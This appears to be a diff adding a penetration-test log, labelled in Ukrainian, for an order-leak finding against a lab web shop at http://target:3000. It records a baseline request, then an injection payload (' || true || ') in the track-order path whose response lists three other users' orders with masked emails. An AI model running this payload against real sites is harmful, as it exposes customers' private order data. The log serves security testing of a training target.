@@ -1,0 +1,51 @@
+=== V4: витік замовлень, GET /rest/track-order/:id ===
+Час (UTC): 2026-12-29T07:19:01Z
+Цільовий стенд: http://target:3000
+Вердикт: EXPLOITED
+Пояснення: Повернуто 3 замовлень інших користувачів
+
+--- Пара 1: GET /rest/track-order/0
+>>> REQUEST GET /rest/track-order/0 HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 45
+ETag: W/"2d-Dl07DsMJKKyeux4Bxb70n/Cccwg"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:19:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.106 с)
+
+{"status":"success","data":[{"orderId":"0"}]}
+
+--- Пара 2: GET /rest/track-order/%27%20%7C%7C%20true%20%7C%7C%20%27
+>>> REQUEST GET /rest/track-order/%27%20%7C%7C%20true%20%7C%7C%20%27 HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 920
+ETag: W/"398-uOW0UKjeCXnxcf6k9KE6wlg+024"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:19:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.012 с)
+
+{"status":"success","data":[{"orderId":"5267-fc8ffeb249e1ba67","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"4","delivered":false,"_id":"DPSHKJSCbgwGmBP2X"},{"orderId":"5267-1bc7ea439a63ee99","email":"*dm*n@j**c*-sh.*p","totalPrice":26.97,"bonus":3,"products":[{"quantity":3,"name":"Eggfruit Juice (500ml)","price":8.99,"total":26.97,"bonus":3}],"eta":"0","delivered":true,"_id":"fWGiNaTGeXhr7rbsu"},{"orderId":"fe01-7b8b6ea9330bce27","email":"d*m*","totalPrice":30.92,"bonus":0,"products":[{"quantity":3,"name":"Apple Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":5,"name":"Raspberry Juice (1000ml)","price":4.99,"total":24.950000000000003,"bonus":0}],"eta":"0","delivered":true,"_id":"W9cBmt5FsFrEXw2C5"}]}
